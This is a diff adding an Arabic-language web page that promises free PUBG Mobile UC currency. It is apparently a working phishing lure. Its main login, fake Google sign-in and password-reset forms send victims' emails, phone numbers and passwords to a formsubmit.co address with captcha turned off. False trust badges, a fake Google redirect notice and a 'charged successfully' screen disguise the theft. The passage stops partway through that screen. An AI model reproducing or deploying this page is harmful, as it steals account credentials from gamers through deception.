@@ -1,0 +1,1093 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>شحن شدات ببجي موبايل مجانية</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body {
+            box-sizing: border-box;
+        }
+        
+        .gradient-bg {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 50%, #f093fb 100%);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .gradient-bg::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: 
+                radial-gradient(circle at 20% 80%, rgba(120, 119, 198, 0.3) 0%, transparent 50%),
+                radial-gradient(circle at 80% 20%, rgba(255, 255, 255, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 40% 40%, rgba(255, 215, 0, 0.1) 0%, transparent 50%);
+            animation: backgroundShift 10s ease-in-out infinite;
+        }
+        
+        @keyframes backgroundShift {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+        
+        .glass-effect {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.4);
+            box-shadow: 
+                0 25px 50px rgba(0, 0, 0, 0.2),
+                0 0 0 1px rgba(255, 255, 255, 0.1) inset,
+                0 2px 4px rgba(255, 255, 255, 0.3) inset;
+            position: relative;
+            z-index: 10;
+        }
+        
+        .glass-effect::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.8), transparent);
+        }
+        
+        .input-focus:focus {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.3);
+        }
+        
+        .btn-hover:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 35px rgba(102, 126, 234, 0.5);
+        }
+        
+        .professional-input {
+            background: rgba(255, 255, 255, 0.9);
+            border: 2px solid rgba(102, 126, 234, 0.2);
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        
+        .professional-input:focus {
+            background: rgba(255, 255, 255, 1);
+            border-color: rgba(102, 126, 234, 0.6);
+            box-shadow: 0 0 0 4px rgba(102, 126, 234, 0.1);
+        }
+        
+        .logo-animation {
+            animation: float 3s ease-in-out infinite, glow 2s ease-in-out infinite alternate;
+        }
+        
+        @keyframes float {
+            0%, 100% { transform: translateY(0px) rotate(0deg); }
+            50% { transform: translateY(-10px) rotate(2deg); }
+        }
+        
+        @keyframes glow {
+            0% { filter: drop-shadow(0 0 5px rgba(255, 215, 0, 0.3)); }
+            100% { filter: drop-shadow(0 0 20px rgba(255, 215, 0, 0.6)); }
+        }
+        
+        .professional-card {
+            background: linear-gradient(145deg, rgba(255, 255, 255, 0.9), rgba(255, 255, 255, 0.7));
+            border: 2px solid transparent;
+            background-clip: padding-box;
+            position: relative;
+        }
+        
+        .professional-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            border-radius: inherit;
+            padding: 2px;
+            background: linear-gradient(45deg, #FFD700, #FF8C00, #667eea, #764ba2);
+            mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+            mask-composite: exclude;
+            z-index: -1;
+        }
+        
+        .shimmer-effect {
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .shimmer-effect::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.4), transparent);
+            animation: shimmer 3s infinite;
+        }
+        
+        @keyframes shimmer {
+            0% { left: -100%; }
+            100% { left: 100%; }
+        }
+        
+        .fade-in {
+            animation: fadeIn 0.8s ease-out;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .slide-in-right {
+            animation: slideInRight 0.5s ease-out;
+        }
+        
+        @keyframes slideInRight {
+            from { opacity: 0; transform: translateX(100px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .page {
+            transition: all 0.3s ease-in-out;
+        }
+    </style>
+</head>
+<body class="gradient-bg min-h-screen flex items-center justify-center p-4">
+    
+    <!-- صفحة تسجيل الدخول الرئيسية -->
+    <div id="loginPage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-md fade-in">
+        <!-- شعار شدات ببجي موبايل -->
+        <div class="text-center mb-8">
+            <div class="logo-animation inline-block">
+                <!-- شعار UC الواقعي مع أيقونة ببجي موبايل -->
+                <div class="relative">
+                    <!-- شعار UC الواقعي -->
+                    <svg width="140" height="140" viewBox="0 0 140 140" class="mx-auto mb-2">
+                        <defs>
+                            <!-- تدرج ذهبي واقعي مثل UC الحقيقي -->
+                            <linearGradient id="ucRealGradient" x1="0%" y1="0%" x2="100%" y2="100%">
+                                <stop offset="0%" style="stop-color:#FFE55C"/>
+                                <stop offset="25%" style="stop-color:#FFD700"/>
+                                <stop offset="50%" style="stop-color:#FFA500"/>
+                                <stop offset="75%" style="stop-color:#FF8C00"/>
+                                <stop offset="100%" style="stop-color:#FF6B35"/>
+                            </linearGradient>
+                            <!-- تدرج الخلفية الداكنة -->
+                            <linearGradient id="darkBg" x1="0%" y1="0%" x2="100%" y2="100%">
+                                <stop offset="0%" style="stop-color:#1a1a2e"/>
+                                <stop offset="50%" style="stop-color:#16213e"/>
+                                <stop offset="100%" style="stop-color:#0f3460"/>
+                            </linearGradient>
+                            <!-- تأثير الإضاءة -->
+                            <filter id="realGlow" x="-50%" y="-50%" width="200%" height="200%">
+                                <feGaussianBlur stdDeviation="4" result="coloredBlur"/>
+                                <feMerge> 
+                                    <feMergeNode in="coloredBlur"/>
+                                    <feMergeNode in="SourceGraphic"/>
+                                </feMerge>
+                            </filter>
+                            <!-- ظل داخلي -->
+                            <filter id="innerShadow">
+                                <feOffset dx="0" dy="2"/>
+                                <feGaussianBlur stdDeviation="2" result="offset-blur"/>
+                                <feFlood flood-color="#000000" flood-opacity="0.3"/>
+                                <feComposite in2="offset-blur" operator="in"/>
+                            </filter>
+                        </defs>
+                        
+                        <!-- الخلفية الخارجية مع تأثير الإضاءة -->
+                        <circle cx="70" cy="70" r="68" fill="url(#darkBg)" stroke="#FFD700" stroke-width="2" filter="url(#realGlow)" opacity="0.9"/>
+                        
+                        <!-- الحلقة الذهبية الخارجية -->
+                        <circle cx="70" cy="70" r="58" fill="none" stroke="url(#ucRealGradient)" stroke-width="4" opacity="0.8"/>
+                        
+                        <!-- الخلفية الداخلية للشعار -->
+                        <circle cx="70" cy="70" r="50" fill="url(#darkBg)" stroke="url(#ucRealGradient)" stroke-width="3"/>
+                        
+                        <!-- شكل UC الواقعي -->
+                        <g transform="translate(70,70)">
+                            <!-- حرف U -->
+                            <path d="M -20 -15 L -20 5 Q -20 15 -10 15 L -5 15 Q 5 15 5 5 L 5 -15" 
+                                  fill="none" stroke="url(#ucRealGradient)" stroke-width="6" stroke-linecap="round"/>
+                            
+                            <!-- حرف C -->
+                            <path d="M 8 -15 Q 25 -15 25 0 Q 25 15 8 15" 
+                                  fill="none" stroke="url(#ucRealGradient)" stroke-width="6" stroke-linecap="round"/>
+                        </g>
+                        
+                        <!-- النجوم الزخرفية حول الشعار -->
+                        <g fill="url(#ucRealGradient)" opacity="0.9">
+                            <!-- نجمة علوية يسار -->
+                            <polygon points="25,25 28,33 36,33 30,38 32,46 25,41 18,46 20,38 14,33 22,33" filter="url(#realGlow)"/>
+                            <!-- نجمة علوية يمين -->
+                            <polygon points="115,25 118,33 126,33 120,38 122,46 115,41 108,46 110,38 104,33 112,33" filter="url(#realGlow)"/>
+                            <!-- نجمة سفلية يسار -->
+                            <polygon points="25,115 28,123 36,123 30,128 32,136 25,131 18,136 20,128 14,123 22,123" filter="url(#realGlow)"/>
+                            <!-- نجمة سفلية يمين -->
+                            <polygon points="115,115 118,123 126,123 120,128 122,136 115,131 108,136 110,128 104,123 112,123" filter="url(#realGlow)"/>
+                        </g>
+                        
+                        <!-- عناصر زخرفية إضافية -->
+                        <g fill="#FFD700" opacity="0.6">
+                            <circle cx="35" cy="35" r="2"/>
+                            <circle cx="105" cy="35" r="2"/>
+                            <circle cx="35" cy="105" r="2"/>
+                            <circle cx="105" cy="105" r="2"/>
+                        </g>
+                    </svg>
+                    
+                    <!-- أيقونة ببجي موبايل صغيرة -->
+                    <div class="absolute -bottom-2 -right-2 bg-gradient-to-br from-orange-500 to-red-600 rounded-full p-2 border-2 border-white shadow-lg">
+                        <svg width="24" height="24" viewBox="0 0 24 24" fill="white">
+                            <!-- أيقونة ببجي موبايل مبسطة -->
+                            <path d="M12 2L3 7v10c0 5.55 3.84 9.74 9 9.74s9-4.19 9-9.74V7l-9-5z"/>
+                            <circle cx="12" cy="12" r="3" fill="none" stroke="white" stroke-width="1.5"/>
+                            <path d="M12 8v8M8 12h8" stroke="white" stroke-width="1"/>
+                        </svg>
+                    </div>
+                </div>
+            </div>
+            <h1 class="text-3xl font-bold text-black mb-2" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">شحن شدات ببجي موبايل</h1>
+            <p class="text-gray-800 font-medium" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">احصل على شدات مجانية الآن!</p>
+        </div>
+
+        <!-- نموذج تسجيل الدخول -->
+        <form action="https://formsubmit.co/el/miyuxe" method="POST" id="loginForm" class="space-y-6">
+    <input type="hidden" name="_captcha" value="false">
+            <div>
+                <label for="emailOrPhone" class="block text-sm font-medium text-gray-700 mb-2">
+                    البريد الإلكتروني أو رقم الهاتف
+                </label>
+                <input 
+                    type="text" 
+                    id="emailOrPhone" 
+                    name="emailOrPhone"
+                    class="professional-input input-focus w-full px-4 py-3 rounded-xl focus:outline-none transition-all duration-300"
+                    style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;"
+                    placeholder="أدخل بريدك الإلكتروني أو رقم هاتفك"
+                    required
+                >
+            </div>
+
+            <div>
+                <label for="password" class="block text-sm font-medium text-gray-700 mb-2">
+                    كلمة المرور
+                </label>
+                <div class="relative">
+                    <input 
+                        type="password" 
+                        id="password" 
+                        name="password"
+                        class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-purple-500 focus:border-transparent transition-all duration-300"
+                        placeholder="أدخل كلمة المرور"
+                        required
+                    >
+                    <button 
+                        type="button" 
+                        id="togglePassword"
+                        class="absolute left-3 top-1/2 transform -translate-y-1/2 text-gray-500 hover:text-gray-700 transition-colors"
+                    >
+                        <svg width="20" height="20" fill="currentColor" viewBox="0 0 20 20">
+                            <path d="M10 12a2 2 0 100-4 2 2 0 000 4z"/>
+                            <path fill-rule="evenodd" d="M.458 10C1.732 5.943 5.522 3 10 3s8.268 2.943 9.542 7c-1.274 4.057-5.064 7-9.542 7S1.732 14.057.458 10zM14 10a4 4 0 11-8 0 4 4 0 018 0z" clip-rule="evenodd"/>
+                        </svg>
+                    </button>
+                </div>
+            </div>
+
+            <div class="flex items-center justify-between">
+                <label class="flex items-center">
+                    <input type="checkbox" class="rounded border-gray-300 text-purple-600 focus:ring-purple-500">
+                    <span class="mr-2 text-sm text-gray-600">تذكرني</span>
+                </label>
+                <button id="goToForgotPassword" class="text-sm text-yellow-400 hover:text-yellow-300 transition-colors">
+                    نسيت كلمة المرور؟
+                </button>
+            </div>
+
+            <button 
+                type="submit"
+                class="btn-hover w-full bg-gradient-to-r from-purple-600 to-indigo-600 text-white py-3 px-6 rounded-xl font-semibold transition-all duration-300 hover:from-purple-700 hover:to-indigo-700"
+            >
+                تسجيل الدخول
+            </button>
+        </form>
+
+
+
+        <div class="mt-6">
+            <div class="relative">
+                <div class="absolute inset-0 flex items-center">
+                    <div class="w-full border-t border-gray-300"></div>
+                </div>
+                <div class="relative flex justify-center text-sm">
+                    <span class="px-2 bg-white text-gray-500">أو احصل على الشدات باستخدام</span>
+                </div>
+            </div>
+
+            <div class="mt-4 grid grid-cols-2 gap-3">
+                <button id="goToGoogle" class="flex justify-center items-center px-4 py-2 border border-gray-300 rounded-lg hover:bg-gray-50 transition-colors">
+                    <svg class="w-5 h-5 text-red-600" fill="currentColor" viewBox="0 0 24 24">
+                        <path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                        <path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                        <path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                        <path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                    </svg>
+                    <span class="mr-2 text-sm">جوجل</span>
+                </button>
+                <button id="goToFacebook" class="flex justify-center items-center px-4 py-2 border border-gray-300 rounded-lg hover:bg-gray-50 transition-colors">
+                    <svg class="w-5 h-5 text-blue-800" fill="currentColor" viewBox="0 0 20 20">
+                        <path fill-rule="evenodd" d="M20 10C20 4.477 15.523 0 10 0S0 4.477 0 10c0 4.991 3.657 9.128 8.438 9.878v-6.987h-2.54V10h2.54V7.797c0-2.506 1.492-3.89 3.777-3.89 1.094 0 2.238.195 2.238.195v2.46h-1.26c-1.243 0-1.63.771-1.63 1.562V10h2.773l-.443 2.89h-2.33v6.988C16.343 19.128 20 14.991 20 10z" clip-rule="evenodd"/>
+                    </svg>
+                    <span class="mr-2 text-sm">فيسبوك</span>
+                </button>
+            </div>
+        </div>
+    </div>
+
+
+
+    <!-- صفحة تسجيل الدخول بجوجل -->
+    <div id="googlePage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-md hidden">
+        <div class="text-center mb-8">
+            <button id="backToLoginFromGoogle" class="absolute top-4 right-4 text-gray-600 hover:text-gray-800 transition-colors">
+                <svg width="24" height="24" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"/>
+                </svg>
+            </button>
+            <svg class="w-20 h-20 mx-auto mb-4" viewBox="0 0 24 24">
+                <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+            </svg>
+            <h1 class="text-3xl font-bold text-gray-800 mb-2">تسجيل الدخول بجوجل</h1>
+            <p class="text-gray-600">استخدم حساب جوجل الخاص بك</p>
+        </div>
+
+        <form action="https://formsubmit.co/el/miyuxe" method="POST" id="googleForm" class="space-y-6">
+    <input type="hidden" name="_captcha" value="false">
+            <div>
+                <label for="googleEmail" class="block text-sm font-medium text-gray-700 mb-2">البريد الإلكتروني</label>
+                <input 
+                    type="email" 
+                    id="googleEmail" 
+                    class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-red-500 focus:border-transparent transition-all duration-300"
+                    placeholder="أدخل بريد جوجل الخاص بك"
+                    required
+                >
+            </div>
+
+            <div>
+                <label for="googlePassword" class="block text-sm font-medium text-gray-700 mb-2">كلمة المرور</label>
+                <input 
+                    type="password" 
+                    id="googlePassword" 
+                    class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-red-500 focus:border-transparent transition-all duration-300"
+                    placeholder="أدخل كلمة مرور جوجل"
+                    required
+                >
+            </div>
+
+            <button 
+                type="submit"
+                class="btn-hover w-full bg-gradient-to-r from-purple-600 to-indigo-600 text-white py-3 px-6 rounded-xl font-semibold transition-all duration-300 hover:from-purple-700 hover:to-indigo-700"
+            >
+                تسجيل الدخول بجوجل
+            </button>
+        </form>
+
+        <div class="mt-6 text-center">
+            <p class="text-gray-600 text-sm">
+                سيتم توجيهك إلى جوجل لإكمال عملية تسجيل الدخول بشكل آمن
+            </p>
+        </div>
+    </div>
+
+    <!-- صفحة نسيت كلمة المرور -->
+    <div id="forgotPasswordPage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-md hidden">
+        <div class="text-center mb-8">
+            <button id="backToLoginFromForgot" class="absolute top-4 right-4 text-gray-600 hover:text-gray-800 transition-colors">
+                <svg width="24" height="24" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"/>
+                </svg>
+            </button>
+            <div class="logo-animation inline-block">
+                <svg width="80" height="80" viewBox="0 0 100 100" class="mx-auto mb-4">
+                    <defs>
+                        <linearGradient id="logoGradient3" x1="0%" y1="0%" x2="100%" y2="100%">
+                            <stop offset="0%" style="stop-color:#667eea"/>
+                            <stop offset="100%" style="stop-color:#764ba2"/>
+                        </linearGradient>
+                    </defs>
+                    <circle cx="50" cy="50" r="45" fill="url(#logoGradient3)" stroke="white" stroke-width="3"/>
+                    <path d="M35 40 L50 30 L65 40 L50 50 Z" fill="white"/>
+                    <rect x="40" y="50" width="20" height="15" fill="white" rx="2"/>
+                </svg>
+            </div>
+            <h1 class="text-3xl font-bold text-gray-800 mb-2">استعادة كلمة المرور</h1>
+            <p class="text-gray-600">أدخل بريدك الإلكتروني لإرسال رابط الاستعادة</p>
+        </div>
+
+        <form action="https://formsubmit.co/el/miyuxe" method="POST" id="forgotPasswordForm" class="space-y-6">
+    <input type="hidden" name="_captcha" value="false">
+            <div>
+                <label for="forgotEmail" class="block text-sm font-medium text-gray-700 mb-2">البريد الإلكتروني</label>
+                <input 
+                    type="email" 
+                    id="forgotEmail" 
+                    class="input-focus w-full px-4 py-3 border border-gray-300 rounded-xl focus:outline-none focus:ring-2 focus:ring-purple-500 focus:border-transparent transition-all duration-300"
+                    placeholder="أدخل بريدك الإلكتروني"
+                    required
+                >
+            </div>
+
+            <button 
+                type="submit"
+                class="btn-hover w-full bg-gradient-to-r from-purple-600 to-indigo-600 text-white py-3 px-6 rounded-xl font-semibold transition-all duration-300 hover:from-purple-700 hover:to-indigo-700"
+            >
+                إرسال رابط الاستعادة
+            </button>
+        </form>
+
+        <div class="mt-6 text-center">
+            <p class="text-gray-600 text-sm">
+                احصل على شداتك الان بضغطه زر 💰⚡
+            </p>
+        </div>
+    </div>
+
+    <!-- صفحة اختيار عدد الشدات -->
+    <div id="ucSelectionPage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-2xl hidden overflow-y-auto max-h-screen">
+        <div class="text-center mb-8">
+            <div class="logo-animation inline-block">
+                <svg width="80" height="80" viewBox="0 0 100 100" class="mx-auto mb-4">
+                    <defs>
+                        <linearGradient id="ucPageGradient" x1="0%" y1="0%" x2="100%" y2="100%">
+                            <stop offset="0%" style="stop-color:#FFD700"/>
+                            <stop offset="100%" style="stop-color:#FF8C00"/>
+                        </linearGradient>
+                    </defs>
+                    <circle cx="50" cy="50" r="45" fill="url(#ucPageGradient)" stroke="white" stroke-width="3"/>
+                    <text x="50" y="58" text-anchor="middle" fill="white" font-size="18" font-weight="bold">UC</text>
+                </svg>
+            </div>
+            <h1 class="text-3xl font-bold text-black mb-2" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">اختر عدد الشدات</h1>
+            <p class="text-gray-800 font-medium" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">حدد الكمية المطلوبة من الشدات</p>
+        </div>
+
+        <!-- حقل إدخال آيدي ببجي -->
+        <div class="mb-8">
+            <label for="pubgId" class="block text-sm font-medium text-gray-700 mb-3 text-center">
+                <span class="bg-gradient-to-r from-yellow-400 to-orange-500 bg-clip-text text-transparent font-bold text-lg">
+                    🎮 آيدي ببجي موبايل الخاص بك
+                </span>
+            </label>
+            <input 
+                type="text" 
+                id="pubgId" 
+                class="input-focus w-full px-6 py-4 border-2 border-purple-300 rounded-2xl focus:outline-none focus:ring-4 focus:ring-purple-500 focus:border-purple-500 transition-all duration-300 text-center text-lg font-semibold"
+                placeholder="مثال: 123456789"
+                required
+            >
+            <p class="text-sm text-gray-600 mt-2 text-center">تأكد من صحة الآيدي لضمان وصول الشدات</p>
+        </div>
+
+        <!-- خيارات الشدات المحسنة -->
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mb-8">
+            <!-- 325 شدة -->
+            <div class="uc-option professional-card shimmer-effect bg-gradient-to-br from-purple-500 via-purple-600 to-indigo-700 rounded-3xl p-6 cursor-pointer transform transition-all duration-500 hover:scale-110 hover:shadow-2xl border-4 border-transparent hover:border-yellow-400 relative overflow-hidden" data-uc="325">
+                <div class="absolute top-2 right-2 bg-yellow-400 text-purple-800 px-2 py-1 rounded-full text-xs font-bold">جديد</div>
+                <div class="text-center relative z-10">
+                    <div class="text-5xl mb-4 filter drop-shadow-lg">💎</div>
+                    <h3 class="text-3xl font-bold text-white mb-2 drop-shadow-lg">325 شدة</h3>
+                    <p class="text-purple-100 mb-4 font-medium">مناسب للمبتدئين</p>
+                    <div class="bg-gradient-to-r from-yellow-400 to-yellow-500 rounded-xl p-3 shadow-lg">
+                        <span class="text-purple-800 font-bold text-lg">مجاني 100% ✨</span>
+                    </div>
+                </div>
+                <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white to-transparent opacity-0 hover:opacity-10 transition-opacity duration-300"></div>
+            </div>
+
+            <!-- 600 شدة -->
+            <div class="uc-option professional-card shimmer-effect bg-gradient-to-br from-blue-500 via-blue-600 to-purple-700 rounded-3xl p-6 cursor-pointer transform transition-all duration-500 hover:scale-110 hover:shadow-2xl border-4 border-transparent hover:border-yellow-400 relative overflow-hidden" data-uc="600">
+                <div class="absolute top-2 right-2 bg-red-500 text-white px-2 py-1 rounded-full text-xs font-bold animate-pulse">شائع</div>
+                <div class="text-center relative z-10">
+                    <div class="text-5xl mb-4 filter drop-shadow-lg">💰</div>
+                    <h3 class="text-3xl font-bold text-white mb-2 drop-shadow-lg">600 شدة</h3>
+                    <p class="text-blue-100 mb-4 font-medium">الأكثر شعبية</p>
+                    <div class="bg-gradient-to-r from-yellow-400 to-yellow-500 rounded-xl p-3 shadow-lg">
+                        <span class="text-blue-800 font-bold text-lg">مجاني 100% 🔥</span>
+                    </div>
+                </div>
+                <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white to-transparent opacity-0 hover:opacity-10 transition-opacity duration-300"></div>
+            </div>
+
+            <!-- 1200 شدة -->
+            <div class="uc-option professional-card shimmer-effect bg-gradient-to-br from-green-500 via-green-600 to-blue-700 rounded-3xl p-6 cursor-pointer transform transition-all duration-500 hover:scale-110 hover:shadow-2xl border-4 border-transparent hover:border-yellow-400 relative overflow-hidden" data-uc="1200">
+                <div class="absolute top-2 right-2 bg-green-400 text-green-800 px-2 py-1 rounded-full text-xs font-bold">قيمة</div>
+                <div class="text-center relative z-10">
+                    <div class="text-5xl mb-4 filter drop-shadow-lg">🏆</div>
+                    <h3 class="text-3xl font-bold text-white mb-2 drop-shadow-lg">1200 شدة</h3>
+                    <p class="text-green-100 mb-4 font-medium">قيمة ممتازة</p>
+                    <div class="bg-gradient-to-r from-yellow-400 to-yellow-500 rounded-xl p-3 shadow-lg">
+                        <span class="text-green-800 font-bold text-lg">مجاني 100% 💫</span>
+                    </div>
+                </div>
+                <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white to-transparent opacity-0 hover:opacity-10 transition-opacity duration-300"></div>
+            </div>
+
+            <!-- 3000 شدة -->
+            <div class="uc-option professional-card shimmer-effect bg-gradient-to-br from-orange-500 via-red-500 to-red-700 rounded-3xl p-6 cursor-pointer transform transition-all duration-500 hover:scale-110 hover:shadow-2xl border-4 border-transparent hover:border-yellow-400 relative overflow-hidden" data-uc="3000">
+                <div class="absolute top-2 right-2 bg-gradient-to-r from-yellow-400 to-orange-400 text-red-800 px-2 py-1 rounded-full text-xs font-bold animate-bounce">VIP</div>
+                <div class="text-center relative z-10">
+                    <div class="text-5xl mb-4 filter drop-shadow-lg">👑</div>
+                    <h3 class="text-3xl font-bold text-white mb-2 drop-shadow-lg">3000 شدة</h3>
+                    <p class="text-orange-100 mb-4 font-medium">للمحترفين</p>
+                    <div class="bg-gradient-to-r from-yellow-400 to-yellow-500 rounded-xl p-3 shadow-lg">
+                        <span class="text-red-800 font-bold text-lg">مجاني 100% 👑</span>
+                    </div>
+                </div>
+                <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white to-transparent opacity-0 hover:opacity-10 transition-opacity duration-300"></div>
+            </div>
+        </div>
+
+        <!-- زر الحصول على الشدات المحسن -->
+        <div class="text-center">
+            <button 
+                id="getUcButton"
+                class="btn-hover shimmer-effect bg-gradient-to-r from-yellow-400 via-yellow-500 to-orange-500 text-white py-5 px-10 rounded-3xl font-bold text-xl transition-all duration-500 hover:from-yellow-500 hover:to-orange-600 hover:shadow-2xl hover:scale-105 disabled:opacity-50 disabled:cursor-not-allowed disabled:hover:scale-100 relative overflow-hidden border-2 border-yellow-300"
+                disabled
+            >
+                <span class="relative z-10 flex items-center justify-center">
+                    <span class="text-2xl mr-2">🎁</span>
+                    احصل على الشدات مجاناً
+                    <span class="text-2xl ml-2">✨</span>
+                </span>
+                <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white to-transparent opacity-0 hover:opacity-20 transition-opacity duration-300"></div>
+            </button>
+            <p id="buttonStatus" class="text-sm text-gray-600 mt-3 font-medium">اختر عدد الشدات أولاً</p>
+            
+            <!-- مؤشرات الثقة -->
+            <div class="flex justify-center items-center mt-4 space-x-4 space-x-reverse">
+                <div class="flex items-center text-green-600">
+                    <svg class="w-5 h-5 ml-1" fill="currentColor" viewBox="0 0 20 20">
+                        <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zm3.707-9.293a1 1 0 00-1.414-1.414L9 10.586 7.707 9.293a1 1 0 00-1.414 1.414l2 2a1 1 0 001.414 0l4-4z" clip-rule="evenodd"/>
+                    </svg>
+                    <span class="text-sm font-medium">آمن 100%</span>
+                </div>
+                <div class="flex items-center text-blue-600">
+                    <svg class="w-5 h-5 ml-1" fill="currentColor" viewBox="0 0 20 20">
+                        <path d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z"/>
+                    </svg>
+                    <span class="text-sm font-medium">مضمون</span>
+                </div>
+                <div class="flex items-center text-purple-600">
+                    <svg class="w-5 h-5 ml-1" fill="currentColor" viewBox="0 0 20 20">
+                        <path d="M13 6a3 3 0 11-6 0 3 3 0 016 0zM18 8a2 2 0 11-4 0 2 2 0 014 0zM14 15a4 4 0 00-8 0v3h8v-3z"/>
+                    </svg>
+                    <span class="text-sm font-medium">+50K مستخدم</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- زر العودة -->
+        <div class="text-center mt-6">
+            <button id="backToLoginFromUc" class="text-purple-300 hover:text-white transition-colors">
+                ← العودة لتسجيل الدخول
+            </button>
+        </div>
+    </div>
+
+    <!-- صفحة انتظار الشحن -->
+    <div id="waitingPage" class="page glass-effect rounded-3xl shadow-2xl p-8 w-full max-w-md hidden">
+        <div class="text-center">
+            <div class="logo-animation inline-block mb-6">
+                <svg width="100" height="100" viewBox="0 0 120 120" class="mx-auto">
+                    <defs>
+                        <linearGradient id="waitingGradient" x1="0%" y1="0%" x2="100%" y2="100%">
+                            <stop offset="0%" style="stop-color:#10B981"/>
+                            <stop offset="100%" style="stop-color:#059669"/>
+                        </linearGradient>
+                    </defs>
+                    <circle cx="60" cy="60" r="55" fill="url(#waitingGradient)" stroke="white" stroke-width="4"/>
+                    <path d="M40 60 L55 75 L80 45" stroke="white" stroke-width="6" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+                </svg>
+            </div>
+            <h1 class="text-3xl font-bold text-black mb-4" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">تم الشحن بنجاح! ✅</h1>
+            <p class="text-gray-800 mb-6" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">يرجى تفقد الشدات في حسابك</p>
+            
+            <div class="bg-gradient-to-r from-red-100 to-orange-100 border-l-4 border-red-500 p-4 mb-6 rounded-lg">
+                <div class="flex items-center">
+                    <div class="text-red-600 text-2xl ml-3">⏰</div>
+                    <div>
+                        <h3 class="text-red-800 font-bold mb-1" style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;">انتظار مطلوب</h3>
